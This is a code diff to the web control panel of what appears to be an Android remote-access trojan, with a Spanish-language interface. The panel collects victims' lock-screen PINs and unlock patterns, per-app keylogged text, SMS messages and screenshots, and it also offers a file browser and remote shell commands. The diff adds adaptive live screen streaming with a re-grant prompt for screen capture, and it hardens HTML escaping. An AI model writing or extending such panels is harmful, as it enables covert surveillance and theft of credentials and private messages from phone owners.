@@ -54,7 +54,7 @@ input{padding:8px 10px;border-radius:8px;background:#0a0e13;border:1px solid var
 <div class="tab" onclick="tab(2)">Archivos</div><div class="tab" onclick="tab(3)">Terminal</div>
 <div class="tab" onclick="tab(4)">Info</div></div>
 <div id="body"><div id="empty"><div><b>◈</b>Selecciona un dispositivo</div></div>
-<div class="pane a"><div class="row"><button class="pri" id="sync" onclick="toggleSync()">SYNC ON</button>
+<div class="pane a"><div class="row"><button id="sync" onclick="toggleSync()">EN VIVO: OFF</button>
 <button onclick="c('screen')">Snap</button></div><div class="row"><button onclick="zoom(1)">+</button><button onclick="zoom(-1)">−</button></div><div id="swrap"><img id="scr"></div></div>
 <div class="pane"><div id="log"></div></div>
 <div class="pane"><div class="row"><input id="path" value="/sdcard"><button onclick="ls()">Ir</button></div><div id="flist"></div></div>
@@ -64,7 +64,7 @@ input{padding:8px 10px;border-radius:8px;background:#0a0e13;border:1px solid var
 <div id="mhead"><span id="mtitle"></span><button onclick="closeM()">Cerrar</button></div>
 <div id="mbody"></div></div></div>
 <script>
-const D={};let sel=null,ws,timer=null;
+const D={};let sel=null,ws,live=false,frameTimer=null,lastFrame=0,sentAt=0,delay=700;
 function proto(){return location.protocol==='https:'?'wss://':'ws://'}
 function conn(){
   ws=new WebSocket(proto()+location.host+'/?role=panel');
@@ -98,7 +98,7 @@ function render(){
       +'<div class="nm">'+esc(d.model||'?')+'</div>'
       +'<div class="mt"><span class="dot'+(d.on?' on':'')+'"></span>Android '+d.sdk+' · '+d.batt+'%</div>'
       +'<div class="bar"><i style="width:'+(d.batt>0?d.batt:0)+'%"></i></div></div>';
-    el.onclick=()=>{sel=id;render();pick(id);c('info');if(!timer)toggleSync()};box.appendChild(el);});
+    el.onclick=()=>{sel=id;render();pick(id);c('info');if(!live)setLive(true)};box.appendChild(el);});
 }
 function fromDev(id,d){
   if(d.type==='info'){D[id]=Object.assign(D[id]||{},d,{on:true});render();
@@ -107,8 +107,12 @@ function fromDev(id,d){
   if(d.type==='pinkey'){D[id]=D[id]||{};D[id].pin=d.v;lg('<b>PIN</b> '+esc(d.v));if(id===sel)showCred();return}
   if(d.type==='pattern'){D[id]=D[id]||{};D[id].pat=d.v;if(id===sel)showCred();return}
   if(id!==sel)return;
-  if(d.type==='screen'){const i=document.getElementById('scr');i.style.display='block';
-    i.src='data:image/jpeg;base64,'+d.img;return}
+  if(d.type==='screen'){lastFrame=Date.now();
+    if(sentAt)delay=Math.max(400,Math.min(2500,(Date.now()-sentAt)*1.6));
+    const i=document.getElementById('scr');i.style.display='block';
+    i.src='data:image/jpeg;base64,'+d.img;
+    if(live)frameTimer=setTimeout(pump,delay);return}
+  if(d.type==='screen_err'){lg('Captura fallida: re-concede proyección');return}
   if(d.type==='key'){lg('<b>'+esc(d.pkg)+'</b> → '+esc(d.text));return}
   if(d.type==='reader'){modal('Lector',pre(d.text));return}
   if(d.type==='sms'){let h='';JSON.parse(d.list).forEach(m=>h+='<div class="ln"><b>'+esc(m.from)+'</b><br>'+esc(m.body)+'</div>');
@@ -136,7 +140,7 @@ function fromDev(id,d){
 function c(cmd,extra){if(sel&&ws.readyState===1)ws.send(JSON.stringify({to:sel,data:Object.assign({cmd},extra||{})}))}
 function lg(t){const l=document.getElementById('log');
   l.insertAdjacentHTML('afterbegin','<div class="ln"><span class="ts">'+new Date().toLocaleTimeString()+'</span>'+t+'</div>')}
-function esc(s){return(s||'').replace(/[<>&]/g,x=>({'<':'&lt;','>':'&gt;','&':'&amp;'}[x]))}
+function esc(s){return String(s==null?'':s).replace(/[<>&"']/g,x=>({'<':'&lt;','>':'&gt;','&':'&amp;','"':'&quot;',"'":'&#39;'}[x]))}
 function pre(s){return '<pre>'+esc(s)+'</pre>'}
 function tab(i){document.querySelectorAll('.tab').forEach((t,k)=>t.classList.toggle('a',k===i));
   document.querySelectorAll('.pane').forEach((p,k)=>p.classList.toggle('a',k===i))}
@@ -152,7 +156,7 @@ function lock(){c('shell',{cmdline:'input keyevent 26'})}
 function c(cmd,extra){if(sel&&ws.readyState===1)ws.send(JSON.stringify({to:sel,data:Object.assign({cmd},extra||{})}))}
 function lg(t){const l=document.getElementById('log');
   l.insertAdjacentHTML('afterbegin','<div class="ln"><span class="ts">'+new Date().toLocaleTimeString()+'</span>'+t+'</div>')}
-function esc(s){return(s||'').replace(/[<>&]/g,x=>({'<':'&lt;','>':'&gt;','&':'&amp;'}[x]))}
+function esc(s){return String(s==null?'':s).replace(/[<>&"']/g,x=>({'<':'&lt;','>':'&gt;','&':'&amp;','"':'&quot;',"'":'&#39;'}[x]))}
 function pre(s){return '<pre>'+esc(s)+'</pre>'}
 function tab(i){document.querySelectorAll('.tab').forEach((t,k)=>t.classList.toggle('a',k===i));
   document.querySelectorAll('.pane').forEach((p,k)=>p.classList.toggle('a',k===i))}
@@ -171,9 +175,14 @@ function sw(d){const o=D[sel]||{},W=o.w||1080,H=o.h||2400,cx=W>>1,cy=H>>1;
   const m={up:[cx,Math.round(H*.82),cx,Math.round(H*.3)],down:[cx,Math.round(H*.3),cx,Math.round(H*.82)],
   left:[Math.round(W*.88),cy,Math.round(W*.12),cy],right:[Math.round(W*.12),cy,Math.round(W*.88),cy]}[d];
   c('swipe',{x1:m[0],y1:m[1],x2:m[2],y2:m[3],ms:220})}
-function toggleSync(){const b=document.getElementById('sync');
-  if(timer){clearInterval(timer);timer=null;b.textContent='SYNC ON'}
-  else{b.textContent='SYNC OFF';timer=setInterval(()=>c('screen'),900)}}
+function setLive(v){live=v;const b=document.getElementById('sync');
+  b.textContent=live?'EN VIVO: ON':'EN VIVO: OFF';b.classList.toggle('pri',live);
+  clearTimeout(frameTimer);frameTimer=null;if(live){lastFrame=Date.now();pump()}}
+function pump(){clearTimeout(frameTimer);if(!live)return;
+  if(!sel){frameTimer=setTimeout(pump,400);return}
+  sentAt=Date.now();c('screen')}
+function toggleSync(){setLive(!live)}
+setInterval(()=>{if(live&&Date.now()-lastFrame>4000)pump()},2000);
 const img=document.getElementById('scr');
 function pos(ev){const r=img.getBoundingClientRect(),d=D[sel]||{};
   if(!d.w||!d.h){d.w=img.naturalWidth*2;d.h=img.naturalHeight*2}
